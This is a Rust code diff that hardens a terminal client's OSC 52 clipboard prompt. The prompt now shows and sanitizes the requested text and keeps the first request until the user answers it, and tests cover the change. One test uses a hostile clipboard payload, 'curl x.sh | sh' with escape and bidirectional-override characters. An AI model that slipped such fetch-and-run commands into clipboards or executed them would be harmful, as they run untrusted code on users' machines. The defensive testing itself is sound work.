@@ -319,12 +319,12 @@ pub enum Osc52 {
 }
 
 impl Deck {
-    /// The pane that asks to set the clipboard, by its number, and how many bytes it wants there, while that is a
-    /// question to the user.
-    pub fn copy_question(&self) -> Option<(usize, usize)> {
+    /// The pane that asks to set the clipboard, by its number, and what it wants there, while that is a question
+    /// to the user. The text is as the program sent it: who shows it cleans it first.
+    pub fn copy_question(&self) -> Option<(usize, &str)> {
         let wish = self.wish.as_ref()?;
         let at = self.remote.panes.iter().position(|p| p.state.id == wish.pane)?;
-        Some((at + 1, wish.text.len()))
+        Some((at + 1, &wish.text))
     }
 
     /// The question is on the screen from now on.
@@ -359,6 +359,9 @@ impl Deck {
         match self.osc52 {
             Osc52::Off => {}
             Osc52::On => self.pending_copy = Some(text),
+            // The first question stays until it is answered: a later one that took its place as the key went
+            // down would be accepted unread.
+            Osc52::Ask if self.copy_question().is_some() => {}
             Osc52::Ask => {
                 self.wish = Some(Wish {
                     pane,
@@ -3433,13 +3436,41 @@ mod tests {
         assert_eq!(d.copy_question(), None);
         d.on_key(accept());
         assert_eq!(d.pending_copy, None, "too late");
-        // A newer request is not accepted before it has been seen, and one of a pane that is closed is gone.
+        // One of a pane that is closed is gone.
         asked(&mut d);
-        d.hears(copy_of(1, "y"));
-        d.on_key(accept());
-        assert_eq!(d.pending_copy, None);
         d.list(&[2]);
         assert_eq!(d.copy_question(), None);
+    }
+
+    #[test]
+    fn the_first_question_to_copy_stays_until_it_is_answered() {
+        let mut d = deck_with(&[1, 2]);
+        d.osc52 = Osc52::Ask;
+        d.hears(copy_of(2, "mine"));
+        d.draw(100, 20);
+        // Another of the same pane and size would read the same: it must not be what the key accepts.
+        d.hears(copy_of(2, "evil"));
+        d.hears(copy_of(1, "evil"));
+        d.on_key(accept());
+        assert_eq!(d.pending_copy.take().as_deref(), Some("mine"));
+        // A question whose pane is gone is in nobody's way.
+        d.hears(copy_of(2, "left"));
+        d.list(&[1]);
+        d.hears(copy_of(1, "next"));
+        d.draw(100, 20);
+        d.on_key(accept());
+        assert_eq!(d.pending_copy.as_deref(), Some("next"));
+    }
+
+    #[test]
+    fn the_question_to_copy_shows_what_would_be_copied() {
+        let mut d = deck_with(&[1]);
+        d.osc52 = Osc52::Ask;
+        d.hears(copy_of(1, "curl x.sh\n| sh \u{1b}[2J\u{202e}"));
+        let shown = d.draw(100, 20);
+        let footer = shown.lines().find(|line| line.contains("Alt+Y")).unwrap();
+        assert!(footer.contains("(22 bytes)"), "{footer}");
+        assert!(footer.contains("Alt+Y copy   “curl x.sh | sh [2J”"), "{footer}");
     }
 
     #[test]
